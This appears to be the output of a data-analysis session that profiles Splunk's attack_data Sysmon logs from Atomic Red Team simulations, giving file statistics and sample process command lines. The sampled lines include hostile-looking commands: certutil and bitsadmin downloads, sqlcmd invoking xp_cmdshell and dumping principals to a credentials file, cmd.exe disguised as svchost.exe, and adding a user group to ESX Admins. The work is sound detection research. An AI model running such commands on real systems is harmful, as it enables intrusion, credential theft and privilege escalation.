@@ -1,0 +1,374 @@
+$ cd /tmp && rm -rf splunk && git clone -q --filter=blob:none --no-checkout https://github.com/splunk/attack_data.git splunk
+$ cd /tmp/splunk && git sparse-checkout set datasets/attack_techniques && GIT_LFS_SKIP_SMUDGE=1 git checkout -q 5950536c6392deaf5332da997ce41c48f4ac4e05
+$ cd /tmp/splunk && git rev-parse HEAD
+checked out 5950536c6392deaf5332da997ce41c48f4ac4e05
+files under attack_techniques: 2464 | yml: 1281
+subdir counts (top 15):
+ subdir
+atomic_red_team                    413
+snapattack                         152
+AD_discovery                        69
+splunk                              63
+                                    43
+powershell_script_block_logging     22
+lateral_movement                    22
+lateral_movement_lolbas             13
+ransomware_notes                    11
+ivanti                              10
+mimikatz                            10
+cobalt_strike                       10
+auditpol_tampering                  10
+credential_extraction                9
+impacket                             9
+
+Sysmon files total: 421 | in atomic_red_team dirs: 102 | techniques: 69 | total MB: 787.4
+size quantiles MB: {0.0: 0.0, 0.25: 0.02, 0.5: 1.93, 0.75: 11.78, 0.9: 18.19, 1.0: 85.03}
+files with 'windows' in name: 93
+
+atomic_red_team yml files: 73 | environment: {'attack_range': 71, 'vm': 2}
+yml keys seen: [('author', 73), ('date', 73), ('description', 73), ('environment', 73), ('id', 73), ('datasets', 70), ('directory', 70), ('mitre_technique', 70), ('dataset', 3), ('references', 3), ('sourcetypes', 3)]
+yml dates: {2020: 36, 2021: 16, 2022: 17, 2023: 1, 2024: 1, 2025: 2}
+example descriptions:
+  Atomic Test Results: Successful Execution of test T1216 related to SyncAppvPublishingServer Signed Script PowerShell Command Execution 
+  Atomic Red Team tests simulating XSL execution with msxsl and wmic.
+   Invoked T1218.009 via AtomicRedTeam and manual execution of regasm and regsvcs.
+  Atomic Test Results: Successful Execution of test T1027-2 Execute base64-encoded PowerShell Successful Execution of test T1027-3 Execute base64-encoded PowerShell from Windows Registry Return value un
+  Atomic Test Results: Return value unclear for test T1047-1 WMI Reconnaissance Users Return value unclear for test T1047-2 WMI Reconnaissance Processes Return value unclear for test T1047-3 WMI Reconna
+  Generation of Atomic Red Team technique T1547.010
+  Atomic Test Results: Successful Execution of test T1546.012-1 IFEO Add Debugger Successful Execution of test T1546.012-2 IFEO Global Flags 
+  Evilginx2 DNS activity captured by Stream. Custom attack_range config using DC to delegate DNS to evilginx2; web traffic proxied through the Splunk server which was running Stream and resolving DNS vi
+  Atomic Test Results: Successful Execution of test T1222.001-1 Take ownership using takeown utility Successful Execution of test T1222.001-2 cacls - Grant permission to specified user or group recursiv
+  Atomic Test Results: Successful Execution of test T1547.001-1 Reg Key Run Successful Execution of test T1547.001-2 Reg Key RunOnce Return value unclear for test T1547.001-3 PowerShell Registry RunOnce
+   Invoked AtomicTestHarnesses and executed T1218.001 manually.
+  Adversaries may abuse the Windows SC.exe to execute malicious commands or payloads which is captured by Windows System logs.
+  summary 0/344 datasets/attack_techniques/T1003.001/atomic_red_team/createdump_windows-sysmon.log events=5
+  summary 25/344 datasets/attack_techniques/T1021.006/winrm_spawned_processes/winrm_spawned_processes_sysmon.log events=3
+  summary 50/344 datasets/attack_techniques/T1049/AD_discovery/windows-sysmon.log events=2989
+  summary 75/344 datasets/attack_techniques/T1059.001/encoded_powershell/windows-sysmon.log events=1185
+  summary 100/344 datasets/attack_techniques/T1068/bluehammer/windows-sysmon.log events=5
+  summary 125/344 datasets/attack_techniques/T1105/atomic_red_team/windows-sysmon_curl.log events=182
+  summary 150/344 datasets/attack_techniques/T1136.001/atomic_red_team/windows-sysmon.log events=6386
+  summary 175/344 datasets/attack_techniques/T1218.001/atomic_red_team/hh_decom_windows-sysmon.log events=6
+  summary 200/344 datasets/attack_techniques/T1222.001/atomic_red_team/windows-sysmon.log events=6868
+  summary 225/344 datasets/attack_techniques/T1531/atomic_red_team/sysmon.log events=5825
+  summary 250/344 datasets/attack_techniques/T1547.012/print_reg/sysmon_print.log events=1
+  summary 275/344 datasets/attack_techniques/T1561.002/mbr_raw_access/sysmon.log events=1769
+  summary 300/344 datasets/attack_techniques/T1566.001/macro/windows-sysmon_control.log events=13053
+  summary 325/344 datasets/attack_techniques/T1574.002/sccm_adsource_dll/sysmon.log events=3
+
+per-file summary: 344 files ok / 344
+atomic_red_team: files 94; events median 1684 sum 386483; proc-creations median 49 sum 16211; distinct images median 16; span_h median 0.14; files with <50 events 35; with 0 process creations 11; with >=1 atomic-cmdline process 41; multi-host files 23
+other subdirs: files 250; events median 268 sum 1091092; proc-creations median 18 sum 43824; distinct images median 8; span_h median 0.13; files with <50 events 107; with 0 process creations 43; with >=1 atomic-cmdline process 20; multi-host files 100
+
+quantiles (atomic_red_team):
+       n_events  n_proc_create  n_distinct_images    span_h  top_image_share
+count     94.00          94.00              94.00     94.00            93.00
+mean    4111.52         172.46              25.00   1774.99             0.54
+std     5339.20         247.74              24.91   7885.21             0.29
+min        1.00           0.00               0.00      0.00             0.12
+10%        4.00           0.00               1.00      0.00             0.24
+25%       14.75           5.00               2.00      0.04             0.32
+50%     1684.00          49.00              15.50      0.14             0.39
+75%     6568.50         341.75              54.00      1.85             0.84
+90%     9916.30         380.80              58.70    271.09             1.00
+max    29042.00        1882.00              74.00  49252.83             1.00
+
+### datasets/attack_techniques/T1547.008/atomic_red_team/windows-sysmon.log | lines 9 parsed 9
+  EventIDs: {'13': 4, '12': 3, '15': 2}
+  hosts: {'win-host-mhaag-attack-range-117': 9} | span: 2022-08-22 20:17:16.246920700+00:00 -> 2022-08-23 02:38:39.085179200+00:00 (0 days 06:21:22.838258500)
+  fields: ['Computer', 'Contents', 'CreationUtcTime', 'Details', 'EventID', 'EventType', 'Hash', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetFilename', 'TargetObject', 'User', 'UtcTime']
+  process creations: 0
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0
+
+### datasets/attack_techniques/T1059.003/atomic_red_team/sqlcmd_windows_sysmon.log | lines 8 parsed 8
+  EventIDs: {'1': 8}
+  hosts: {'ar-win-dc.attackrange.local': 8} | span: 2025-01-31 18:57:04.847244+00:00 -> 2025-01-31 19:50:24.360162700+00:00 (0 days 00:53:19.512918700)
+  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']
+  process creations: 8
+   19:50:24.359         powershell.exe -> sqlcmd.exe             | "C:\Program Files\SqlCmd\sqlcmd.exe" -?
+   19:40:41.351         powershell.exe -> sqlcmd.exe             | "C:\Program Files\SqlCmd\sqlcmd.exe" -i https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1105/src/T1105.zip -o C:\T1105.zip
+   19:07:54.388         powershell.exe -> sqlcmd.exe             | "C:\Program Files\SqlCmd\sqlcmd.exe" -S localhost -U sa -P password123 -Q "EXEC xp_cmdshell 'whoami'" -o C:\Windows\Temp\output.txt
+   19:07:52.295         powershell.exe -> sqlcmd.exe             | "C:\Program Files\SqlCmd\sqlcmd.exe" -S 127.0.0.1 -Q "SELECT name FROM master.sys.databases; SELECT name FROM master.sys.tables" -E
+   19:07:50.228         powershell.exe -> sqlcmd.exe             | "C:\Program Files\SqlCmd\sqlcmd.exe" -S localhost -Q "SELECT * FROM master.sys.server_principals" -o C:\Users\Public\credentials.txt
+   19:00:51.051         powershell.exe -> sqlcmd.exe             | "C:\Program Files\SqlCmd\sqlcmd.exe" -?
+   18:57:17.130         powershell.exe -> find.exe               | "C:\Windows\system32\find.exe" sqlcmd.exe
+   18:57:04.697         powershell.exe -> sqlcmd.exe             | "C:\Program Files\SqlCmd\sqlcmd.exe"
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 1
+
+### datasets/attack_techniques/T1003.001/atomic_red_team/windows-sysmon_creddump.log | lines 32 parsed 32
+  EventIDs: {'10': 32}
+  hosts: {'win-dc-137.attackrange.local': 32} | span: 2022-01-12 16:25:27.413605500+00:00 -> 2022-01-12 16:30:01.802048900+00:00 (0 days 00:04:34.388443400)
+  fields: ['CallTrace', 'Computer', 'EventID', 'GrantedAccess', 'RuleName', 'SourceImage', 'SourceProcessGUID', 'SourceProcessId', 'SourceThreadId', 'SourceUser', 'SystemTime', 'TargetImage', 'TargetProcessGUID', 'TargetProcessId', 'TargetUser', 'UtcTime']
+  process creations: 0
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0
+
+### datasets/attack_techniques/T1574.001/atomic_red_team/windows-sysmon.log | lines 79 parsed 79
+  EventIDs: {'7': 79}
+  hosts: {'win-dc-mhaag-attack-range-602.attackrange.local': 79} | span: 2022-08-18 11:49:18.584271+00:00 -> 2022-08-18 11:49:19.377086500+00:00 (0 days 00:00:00.792815500)
+  fields: ['Company', 'Computer', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'ImageLoaded', 'OriginalFileName', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'Signature', 'SignatureStatus', 'Signed', 'SystemTime', 'User', 'UtcTime']
+  process creations: 0
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0
+
+### datasets/attack_techniques/T1197/atomic_red_team/windows-sysmon.log | lines 130 parsed 130
+  EventIDs: {'1': 130}
+  hosts: {'win-dc-877.attackrange.local': 74, 'win-host-847.attackrange.local': 56} | span: 2021-03-30 16:26:19.219335900+00:00 -> 2026-11-11 21:16:00+00:00 (2052 days 04:49:40.780664100)
+  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']
+  process creations: 130
+   16:33:28.561            splunkd.exe -> splunk-winprintmon.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-winprintmon.exe"
+   16:33:27.201            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe" --ps2
+   16:33:27.889            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe"
+   16:33:26.495            splunkd.exe -> splunk-regmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-regmon.exe"
+   16:33:25.139            splunkd.exe -> splunk-MonitorNoHandle.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-MonitorNoHandle.exe"
+   16:33:25.827            splunkd.exe -> splunk-netmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-netmon.exe"
+   16:33:24.226            splunkd.exe -> splunk-MonitorNoHandle.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-MonitorNoHandle.exe"
+   16:33:24.898            splunkd.exe -> splunk-winprintmon.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-winprintmon.exe"
+   16:33:24.434            splunkd.exe -> splunk-admon.exe       | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-admon.exe"
+   16:33:23.555            splunkd.exe -> splunk-admon.exe       | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-admon.exe"
+   16:33:22.260            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe"
+   16:33:22.882            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe" --ps2
+   16:33:21.619            splunkd.exe -> splunk-netmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-netmon.exe"
+   16:33:20.961            splunkd.exe -> splunk-regmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-regmon.exe"
+   16:33:17.216                cmd.exe -> bitsadmin.exe          | bitsadmin.exe  /complete AtomicBITS 
+   16:33:17.337         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "set "SYSTEMROOT=C:\Windows\Temp" && cmd /c desktopimgdownldr.exe /lockscreenurl:https://raw.githubusercontent.com/re
+   16:33:17.344                cmd.exe -> cmd.exe                | cmd  /c desktopimgdownldr.exe /lockscreenurl:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md /eventName:de
+   16:33:12.370         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "bitsadmin.exe /create AtomicBITS & bitsadmin.exe /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/a
+   16:33:12.376                cmd.exe -> bitsadmin.exe          | bitsadmin.exe  /create AtomicBITS 
+   16:33:12.404                cmd.exe -> bitsadmin.exe          | bitsadmin.exe  /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\Users\ADMINI~1\AppDa
+   16:33:12.438                cmd.exe -> bitsadmin.exe          | bitsadmin.exe  /setnotifycmdline AtomicBITS C:\Windows\system32\notepad.exe "" 
+   16:33:12.467                cmd.exe -> bitsadmin.exe          | bitsadmin.exe  /resume AtomicBITS 
+   16:33:12.496                cmd.exe -> timeout.exe            | timeout  5 
+   16:33:11.076         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "bitsadmin.exe /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team
+   16:33:11.087                cmd.exe -> bitsadmin.exe          | bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 12
+
+### datasets/attack_techniques/T1140/atomic_red_team/expand_windows-sysmon.log | lines 14 parsed 14
+  EventIDs: {'1': 14}
+  hosts: {'ar-win-dc.attackrange.local': 14} | span: 2025-09-19 14:24:21.830261500+00:00 -> 2025-09-19 14:51:35.934870500+00:00 (0 days 00:27:14.104609)
+  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']
+  process creations: 14
+   14:51:35.934                cmd.exe -> expand.exe             | expand  "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-test.cab" -F:* . 
+   14:50:01.613                cmd.exe -> expand.exe             | expand  "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-test.cab" -F:* . 
+   14:48:56.532                cmd.exe -> expand.exe             | expand  "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-test.cab" -F:* . 
+   14:48:37.644                cmd.exe -> expand.exe             | expand  "C:\ProgramData\wonder.cab" -F:* . 
+   14:48:05.159                cmd.exe -> expand.exe             | expand  "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-test.cab" -F:* . 
+   14:47:46.562                cmd.exe -> expand.exe             | expand  "C:\ProgramData\wonder.cab" -F:* . 
+   14:47:16.939                cmd.exe -> expand.exe             | expand  "C:\ProgramData\wonder.cab" -F:* . 
+   14:46:33.392                cmd.exe -> expand.exe             | expand  "C:\ProgramData\wonder.cab" -F:* . 
+   14:45:58.890                cmd.exe -> expand.exe             | expand  "C:\ProgramData\wonder.cab" -F:* . 
+   14:43:29.162                cmd.exe -> expand.exe             | expand  "C:\ProgramData\wonder.cab" -F:* "C:\ProgramData\\"
+   14:40:45.949         powershell.exe -> expand.exe             | "C:\Windows\system32\expand.exe" C:\ProgramData\wonder.cab -F:* C:\ProgramData
+   14:30:01.308                cmd.exe -> expand.exe             | expand  "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-test.cab" -F:* "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-out"
+   14:28:33.097                cmd.exe -> expand.exe             | expand  "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-test.cab" -F:* "C:\Users\ADMINI~1\AppData\Local\Temp\2"
+   14:24:21.826                cmd.exe -> expand.exe             | expand  "C:\Users\ADMINI~1\AppData\Local\Temp\2\art-expand-test.cab" -F:* "C:\Users\ADMINI~1\AppData\Local\Temp\2"
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 12
+
+### datasets/attack_techniques/T1136.001/atomic_red_team/windows-sysmon-esxadmins.log | lines 4 parsed 4
+  EventIDs: {'1': 4}
+  hosts: {'ar-win-dc.attackrange.local': 4} | span: 2024-07-30 16:50:05.051019+00:00 -> 2024-07-30 16:50:34.786036600+00:00 (0 days 00:00:29.735017600)
+  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']
+  process creations: 4
+   16:50:34.784                net.exe -> net1.exe               | C:\Windows\system32\net1 group "ESX Admins" /domain /add
+   16:50:34.765         powershell.exe -> net.exe                | "C:\Windows\system32\net.exe" group "ESX Admins" /domain /add
+   16:50:05.137                net.exe -> net1.exe               | C:\Windows\system32\net1 group "ESX Admins" /domain /add
+   16:50:05.047         powershell.exe -> net.exe                | "C:\Windows\system32\net.exe" group "ESX Admins" /domain /add
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0
+
+### datasets/attack_techniques/T1105/atomic_red_team/windows-sysmon.log | lines 2298 parsed 2288
+  EventIDs: {'10': 1392, '23': 545, '3': 165, '1': 61, '13': 36, '17': 26, '18': 26, '11': 24, '22': 11, '12': 1, '4688': 1}
+  hosts: {'win-dc-792.attackrange.local': 1756, 'win-host-692.attackrange.local': 530, 'ar-win.nas.domain': 2} | span: 2021-03-24 21:49:05.303479700+00:00 -> 2024-12-08 00:09:51.154629+00:00 (1354 days 02:20:45.851149300)
+  fields: ['Archived', 'CallTrace', 'CommandLine', 'Company', 'Computer', 'CreationUtcTime', 'CurrentDirectory', 'Description', 'DestinationHostname', 'DestinationIp', 'DestinationIsIpv6', 'DestinationPort', 'DestinationPortName', 'Details', 'EventID', 'EventType', 'FileVersion', 'GrantedAccess', 'Hashes', 'Image', 'Initiated', 'IntegrityLevel', 'IsExecutable', 'LogonGuid', 'LogonId', 'MandatoryLabel', 'NewProcessId', 'NewProcessName', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentProcessName', 'ParentUser', 'PipeName', 'ProcessGuid', 'ProcessId', 'Product', 'Protocol', 'QueryName', 'QueryResults', 'QueryStatus', 'RuleName', 'SourceHostname', 'SourceImage', 'SourceIp', 'SourceIsIpv6', 'SourcePort', 'SourcePortName', 'SourceProcessGUID', 'SourceProcessId', 'SourceThreadId', 'SubjectDomainName', 'SubjectLogonId', 'SubjectUserName', 'SubjectUserSid', 'SystemTime', 'TargetDomainName', 'TargetFilename', 'TargetImage', 'TargetLogonId', 'TargetObject', 'TargetProcessGUID', 'TargetProcessId', 'TargetUserName', 'TargetUserSid', 'TerminalSessionId', 'TokenElevationType', 'User', 'UtcTime']
+  process creations: 61
+   21:49:21.930         powershell.exe -> whoami.exe             | "C:\Windows\system32\whoami.exe"
+   21:49:21.905         powershell.exe -> HOSTNAME.EXE           | "C:\Windows\system32\HOSTNAME.EXE"
+   21:49:22.210                cmd.exe -> certutil.exe           | certutil  -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt Atomic-license.txt"  
+   21:49:22.204                cmd.exe -> cmd.exe                | "cmd /c certutil -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt Atomic-license.txt"  
+   21:49:22.187         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "cmd /c certutil -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+   21:49:24.384                cmd.exe -> bitsadmin.exe          | C:\Windows\System32\bitsadmin.exe  /transfer qcxjb7 /Priority HIGH https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt C:
+   21:49:24.365         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "C:\Windows\System32\bitsadmin.exe /transfer qcxjb7 /Priority HIGH https://raw.githubusercontent.com/redcanaryco/atom
+   21:49:26.475         powershell.exe -> powershell.exe         | "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" & {(New-Object System.Net.WebClient).DownloadFile(\""https://raw.githubusercontent.com/red
+   21:49:27.294                cmd.exe -> MpCmdRun.exe           | MpCmdRun.exe  -DownloadFile -url https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt -path C:\Users\ADMINI~1\AppData\Loca
+   21:49:27.267         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "cd "%%ProgramData%%\Microsoft\Windows Defender\platform\4.18*" & MpCmdRun.exe -DownloadFile -url https://raw.githubu
+   21:49:27.201                cmd.exe -> svchost.exe            | C:\svchost.exe  /c echo T1105  
+   21:49:27.174         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "copy C:\Windows\System32\cmd.exe C:\svchost.exe & C:\svchost.exe /c echo T1105 > \\localhost\c$\T1105.txt" 
+   21:49:27.036                cmd.exe -> cscript.exe            | CScript.exe  AtomicTestT1105.js //E:JScript 
+   21:49:27.000         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "pushd \\localhost\C$ & echo var fileObject = WScript.createobject("Scripting.FileSystemObject");var newfile = fileOb
+   21:49:42.291           WmiPrvSE.exe -> certutil.exe           | "C:\Windows\System32\certutil.exe" /verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt 
+   21:49:46.511           WmiPrvSE.exe -> certutil.exe           | "C:\Windows\System32\certutil.exe" –verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt 
+   21:49:49.350            splunkd.exe -> splunk-MonitorNoHandle.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-MonitorNoHandle.exe"
+   21:49:50.710            splunkd.exe -> splunk-admon.exe       | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-admon.exe"
+   21:49:50.031            splunkd.exe -> splunk-netmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-netmon.exe"
+   21:49:51.337           WmiPrvSE.exe -> certutil.exe           | "C:\Windows\System32\certutil.exe" ―verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt 
+   21:49:54.742            splunkd.exe -> splunk-netmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-netmon.exe"
+   21:49:55.367            splunkd.exe -> splunk-admon.exe       | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-admon.exe"
+   21:49:55.207           WmiPrvSE.exe -> certutil.exe           | "C:\Windows\System32\certutil.exe" —verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt 
+   21:49:56.039            splunkd.exe -> splunk-MonitorNoHandle.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-MonitorNoHandle.exe"
+   21:49:59.933           WmiPrvSE.exe -> certutil.exe           | "C:\Windows\System32\certutil.exe" -verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt 
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 19
+
+### datasets/attack_techniques/T1059.001/atomic_red_team/enableat_windows-sysmon.log | lines 2 parsed 2
+  EventIDs: {'13': 2}
+  hosts: {'mswin-dc01.attackrange.local': 1, 'mswin-server.attackrange.local': 1} | span: 2023-03-27 20:17:11.482221900+00:00 -> 2023-03-27 20:17:41.614021600+00:00 (0 days 00:00:30.131799700)
+  fields: ['Computer', 'Details', 'EventID', 'EventType', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetObject', 'User', 'UtcTime']
+  process creations: 0
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0
+
+### datasets/attack_techniques/T1562.001/atomic_red_team/hvci_windows-sysmon.log | lines 17 parsed 17
+  EventIDs: {'13': 13, '12': 4}
+  hosts: {'mswin-server.attackrange.local': 17} | span: 2023-04-13 18:21:27.551730900+00:00 -> 2023-04-13 19:32:50.634648900+00:00 (0 days 01:11:23.082918)
+  fields: ['Computer', 'Details', 'EventID', 'EventType', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetObject', 'User', 'UtcTime']
+  process creations: 0
+  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0
+
+### datasets/attack_techniques/T1482/atomic_red_team/windows-sysmon.log | lines 519 parsed 514
+  EventIDs: {'10': 432, '1': 36, '13': 14, '11': 13, '22': 8, '3': 7, '7': 4}
+  hosts: {'win-dc-770.attackrange.local': 514} | span: 2021-01-25 15:56:40.577554500+00:00 -> 2021-01-25 15:59:18.500056100+00:00 (0 days 00:02:37.922501600)
+  fields: ['CallTrace', 'CommandLine', 'Company', 'Computer', 'CreationUtcTime', 'CurrentDirectory', 'Description', 'DestinationHostname', 'DestinationIp', 'DestinationIsIpv6', 'DestinationPort', 'DestinationPortName', 'Details', 'EventID', 'EventType', 'FileVersion', 'GrantedAccess', 'Hashes', 'Image', 'ImageLoaded', 'Initiated', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ProcessGuid', 'ProcessId', 'Product', 'Protocol', 'QueryName', 'QueryResults', 'QueryStatus', 'RuleName', 'Signature', 'SignatureStatus', 'Signed', 'SourceHostname', 'SourceImage', 'SourceIp', 'SourceIsIpv6', 'SourcePort', 'SourcePortName', 'SourceProcessGUID', 'SourceProcessId', 'SourceThreadId', 'SystemTime', 'TargetFilename', 'TargetImage', 'TargetObject', 'TargetProcessGUID', 'TargetProcessId', 'TerminalSessionId', 'User', 'UtcTime']
+  process creations: 36
+   15:56:50.469            splunkd.exe -> splunk-admon.exe       | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-admon.exe"
+   15:56:51.813            splunkd.exe -> splunk-MonitorNoHandle.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-MonitorNoHandle.exe"
+   15:56:51.141            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe"
+   15:56:52.485            splunkd.exe -> splunk-netmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-netmon.exe"
+   15:56:53.719            splunkd.exe -> splunk-winprintmon.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-winprintmon.exe"
+   15:56:53.048            splunkd.exe -> splunk-regmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-regmon.exe"
+   15:56:54.391            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe" --ps2
+   15:56:59.619                cmd.exe -> nltest.exe             | nltest  /domain_trusts 
+   15:56:59.603         powershell.exe -> cmd.exe                | "C:\Windows\system32\cmd.exe" /c "nltest /domain_trusts" 
+   15:56:59.493         powershell.exe -> whoami.exe             | "C:\Windows\system32\whoami.exe"
+   15:56:59.469         powershell.exe -> HOSTNAME.EXE           | "C:\Windows\system32\HOSTNAME.EXE"
+   15:57:07.384         powershell.exe -> nltest.exe             | "C:\Windows\system32\nltest.exe" /domain_trusts /all_trusts
+   15:57:50.468            splunkd.exe -> splunk-regmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-regmon.exe"
+   15:57:51.641            splunkd.exe -> splunk-admon.exe       | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-admon.exe"
+   15:57:51.140            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe"
+   15:57:52.984            splunkd.exe -> splunk-winprintmon.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-winprintmon.exe"
+   15:57:52.312            splunkd.exe -> splunk-netmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-netmon.exe"
+   15:57:53.593            splunkd.exe -> splunk-MonitorNoHandle.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-MonitorNoHandle.exe"
+   15:57:54.265            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe" --ps2
+   15:58:50.482            splunkd.exe -> splunk-winprintmon.exe | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-winprintmon.exe"
+   15:58:51.826            splunkd.exe -> splunk-regmon.exe      | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-regmon.exe"
+   15:58:51.154            splunkd.exe -> splunk-powershell.exe  | "C:\Program Files\SplunkUniversalForwarder\bin\splunk-powershell.exe"
